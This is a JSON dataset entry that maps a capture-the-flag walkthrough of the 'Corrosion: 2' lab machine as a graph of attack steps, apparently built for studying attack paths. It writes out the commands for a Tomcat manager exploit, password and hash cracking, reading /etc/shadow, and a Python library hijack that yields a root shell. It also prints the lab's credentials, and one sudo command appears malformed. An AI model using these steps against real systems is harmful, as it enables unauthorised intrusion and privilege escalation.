@@ -1,0 +1,399 @@
+{
+  "machineName": "Corrosion: 2",
+  "walkthroughAuthor": "Shubham Sharma",
+  "year": "2022",
+  "nodes": [
+    {
+      "nodeID": "1",
+      "stage": "Scanning",
+      "desc": "Use netdiscover to find target IP address",
+      "tools": [
+        "netdiscover"
+      ],
+      "commands": [
+        "netdiscover"
+      ],
+      "services": [],
+      "outcome": "Found target IP <target-ip>. Success"
+    },
+    {
+      "nodeID": "2",
+      "stage": "Scanning",
+      "desc": "Run Nmap service scan to identify open ports",
+      "tools": [
+        "Nmap"
+      ],
+      "commands": [
+        "nmap -sV <target-ip>"
+      ],
+      "services": [
+        "SSH",
+        "HTTP",
+        "Tomcat"
+      ],
+      "outcome": "Discovered open ports 22 (SSH), 80 (HTTP), 8080 (Tomcat). Success"
+    },
+    {
+      "nodeID": "3",
+      "stage": "Reconnaissance",
+      "desc": "Browse HTTP service on port 80",
+      "tools": [
+        "Browser"
+      ],
+      "commands": [],
+      "services": [
+        "HTTP"
+      ],
+      "outcome": "Apache default page displayed, no obvious information. Success"
+    },
+    {
+      "nodeID": "4",
+      "stage": "Reconnaissance",
+      "desc": "Browse Tomcat service on port 8080",
+      "tools": [
+        "Browser"
+      ],
+      "commands": [],
+      "services": [
+        "Tomcat"
+      ],
+      "outcome": "Default Tomcat page displayed, no obvious information. Success"
+    },
+    {
+      "nodeID": "5",
+      "stage": "Scanning",
+      "desc": "Run dirb directory brute force on Tomcat to discover files",
+      "tools": [
+        "dirb"
+      ],
+      "commands": [
+        "dirb http://<target-ip>:8080/ -X .php,.zip"
+      ],
+      "services": [
+        "Tomcat"
+      ],
+      "outcome": "Discovered backup.zip file. Success"
+    },
+    {
+      "nodeID": "6",
+      "stage": "Exploitation",
+      "desc": "Download backup.zip using wget",
+      "tools": [
+        "wget"
+      ],
+      "commands": [
+        "wget http://<target-ip>:8080/backup.zip"
+      ],
+      "services": [],
+      "outcome": "File downloaded successfully. Success"
+    },
+    {
+      "nodeID": "7",
+      "stage": "Exploitation",
+      "desc": "Attempt to unzip backup.zip (password protected)",
+      "tools": [
+        "unzip"
+      ],
+      "commands": [
+        "unzip backup.zip"
+      ],
+      "services": [],
+      "outcome": "Unzip failed due to password protection. Failure"
+    },
+    {
+      "nodeID": "8",
+      "stage": "Exploitation",
+      "desc": "Crack zip password using fcrackzip with rockyou wordlist",
+      "tools": [
+        "fcrackzip"
+      ],
+      "commands": [
+        "fcrackzip -D -p /usr/share/wordlists/rockyou.txt -u backup.zip"
+      ],
+      "services": [],
+      "outcome": "Cracked password @administrator_hi5. Success"
+    },
+    {
+      "nodeID": "9",
+      "stage": "Exploitation",
+      "desc": "Unzip backup.zip with cracked password",
+      "tools": [
+        "unzip"
+      ],
+      "commands": [
+        "unzip backup.zip"
+      ],
+      "services": [],
+      "outcome": "Extracted files including tomcat-users.xml. Success"
+    },
+    {
+      "nodeID": "10",
+      "stage": "Reconnaissance",
+      "desc": "Read tomcat-users.xml to find credentials",
+      "tools": [
+        "cat"
+      ],
+      "commands": [
+        "cat tomcat-users.xml"
+      ],
+      "services": [],
+      "outcome": "Found admin credentials: admin:melehifokivai. Success"
+    },
+    {
+      "nodeID": "11",
+      "stage": "Exploitation",
+      "desc": "Use Metasploit tomcat_mgr_upload exploit with admin credentials",
+      "tools": [
+        "Metasploit"
+      ],
+      "commands": [
+        "use exploit/multi/http/tomcat_mgr_upload",
+        "set rhosts <target-ip>",
+        "set rport 8080",
+        "set httpusername admin",
+        "set httppassword melehifokivai",
+        "exploit"
+      ],
+      "services": [
+        "Tomcat"
+      ],
+      "outcome": "Gained meterpreter session. Success"
+    },
+    {
+      "nodeID": "12",
+      "stage": "Post-exploitation",
+      "desc": "Explore shell, list /home directory",
+      "tools": [],
+      "commands": [
+        "cd /home",
+        "ls"
+      ],
+      "services": [],
+      "outcome": "Found users jaye and randy. Success"
+    },
+    {
+      "nodeID": "13",
+      "stage": "Post-exploitation",
+      "desc": "Switch to user jaye using the same password from backup",
+      "tools": [
+        "su"
+      ],
+      "commands": [
+        "su jaye"
+      ],
+      "services": [],
+      "outcome": "Logged in as jaye. Success"
+    },
+    {
+      "nodeID": "14",
+      "stage": "Post-exploitation",
+      "desc": "Use look tool to read /etc/shadow file",
+      "tools": [
+        "look"
+      ],
+      "commands": [
+        "./look '' /etc/shadow"
+      ],
+      "services": [],
+      "outcome": "Obtained password hashes including randy's. Success"
+    },
+    {
+      "nodeID": "15",
+      "stage": "Exploitation",
+      "desc": "Crack randy's hash with John the Ripper",
+      "tools": [
+        "John the Ripper"
+      ],
+      "commands": [
+        "john --wordlist=/usr/share/wordlists/rockyou.txt hash"
+      ],
+      "services": [],
+      "outcome": "Cracked password: 07051986randy. Success"
+    },
+    {
+      "nodeID": "16",
+      "stage": "Exploitation",
+      "desc": "SSH as randy with cracked password",
+      "tools": [
+        "ssh"
+      ],
+      "commands": [
+        "ssh randy@<target-ip>"
+      ],
+      "services": [
+        "SSH"
+      ],
+      "outcome": "Logged in as randy. Success"
+    },
+    {
+      "nodeID": "17",
+      "stage": "Post-exploitation",
+      "desc": "Check sudo privileges for randy",
+      "tools": [
+        "sudo"
+      ],
+      "commands": [
+        "sudo -l"
+      ],
+      "services": [],
+      "outcome": "Found ability to run python script with sudo. Success"
+    },
+    {
+      "nodeID": "18",
+      "stage": "Reconnaissance",
+      "desc": "Examine randombase64.py script to understand import",
+      "tools": [
+        "cat"
+      ],
+      "commands": [
+        "cat /home/randy/randombase64.py"
+      ],
+      "services": [],
+      "outcome": "Script imports base64 module. Success"
+    },
+    {
+      "nodeID": "19",
+      "stage": "Reconnaissance",
+      "desc": "Locate base64 module file",
+      "tools": [
+        "locate"
+      ],
+      "commands": [
+        "locate base64"
+      ],
+      "services": [],
+      "outcome": "Found /usr/lib/python3.8/base64.py. Success"
+    },
+    {
+      "nodeID": "20",
+      "stage": "Exploitation",
+      "desc": "Modify base64.py to include malicious code for root access",
+      "tools": [
+        "nano"
+      ],
+      "commands": [
+        "nano /usr/lib/python3.8/base64.py"
+      ],
+      "services": [],
+      "outcome": "Added os.system('/bin/bash') to base64.py. Success"
+    },
+    {
+      "nodeID": "21",
+      "stage": "Exploitation",
+      "desc": "Execute randombase64.py with sudo to trigger library hijack",
+      "tools": [
+        "sudo",
+        "python3"
+      ],
+      "commands": [
+        "sudo /usr/lib/python3.8 /home/randy/randombase64.py"
+      ],
+      "services": [],
+      "outcome": "Obtained root shell. Success"
+    },
+    {
+      "nodeID": "22",
+      "stage": "Post-exploitation",
+      "desc": "Read root flag from /root/root.txt",
+      "tools": [
+        "cat"
+      ],
+      "commands": [
+        "cd /root",
+        "cat root.txt"
+      ],
+      "services": [],
+      "outcome": "Retrieved root flag. Success"
+    }
+  ],
+  "edges": [
+    [
+      "1",
+      "2"
+    ],
+    [
+      "2",
+      "3"
+    ],
+    [
+      "2",
+      "4"
+    ],
+    [
+      "3",
+      "5"
+    ],
+    [
+      "4",
+      "5"
+    ],
+    [
+      "5",
+      "6"
+    ],
+    [
+      "6",
+      "7"
+    ],
+    [
+      "6",
+      "8"
+    ],
+    [
+      "8",
+      "9"
+    ],
+    [
+      "9",
+      "10"
+    ],
+    [
+      "10",
+      "11"
+    ],
+    [
+      "11",
+      "12"
+    ],
+    [
+      "12",
+      "13"
+    ],
+    [
+      "13",
+      "14"
+    ],
+    [
+      "14",
+      "15"
+    ],
+    [
+      "15",
+      "16"
+    ],
+    [
+      "16",
+      "17"
+    ],
+    [
+      "17",
+      "18"
+    ],
+    [
+      "18",
+      "19"
+    ],
+    [
+      "19",
+      "20"
+    ],
+    [
+      "20",
+      "21"
+    ],
+    [
+      "21",
+      "22"
+    ]
+  ]
+}
